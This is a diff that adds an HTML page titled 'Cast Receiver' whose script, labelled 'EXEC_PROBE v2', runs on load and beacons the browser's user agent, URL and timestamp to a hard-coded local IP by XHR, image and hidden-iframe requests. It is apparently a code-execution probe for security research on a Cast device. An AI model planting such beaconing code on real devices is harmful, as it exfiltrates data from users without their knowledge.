@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head>
+<body style="background:#000;color:#0f0;font-family:monospace;padding:20px">
+<div id="out">EXEC_PROBE v2</div>
+<script>
+var PI="192.168.9.72";
+var L=[];
+function exfil(tag,extra){
+  var b=JSON.stringify({tag:tag,ua:navigator.userAgent,href:location.href,
+    websql:!!window.openDatabase,t:(new Date).toISOString(),extra:extra||""});
+  L.push(b);
+  try{var x=new XMLHttpRequest();x.open("POST","http://"+PI+":8080/",true);
+    x.setRequestHeader("Content-Type","text/plain");x.send(b);}catch(e){}
+  try{var i=new Image();i.src="http://"+PI+":8080/?d="+encodeURIComponent(b);}catch(e){}
+  try{var f=document.createElement("iframe");f.style.display="none";f.src="http://"+PI+":8080/?p="+encodeURIComponent(b.substring(0,300));document.body.appendChild(f);}catch(e){}
+}
+exfil("EXEC_PROBE_START");
+setTimeout(function(){exfil("EXEC_PROBE_LATE");},5000);
+</script>
+</body></html>
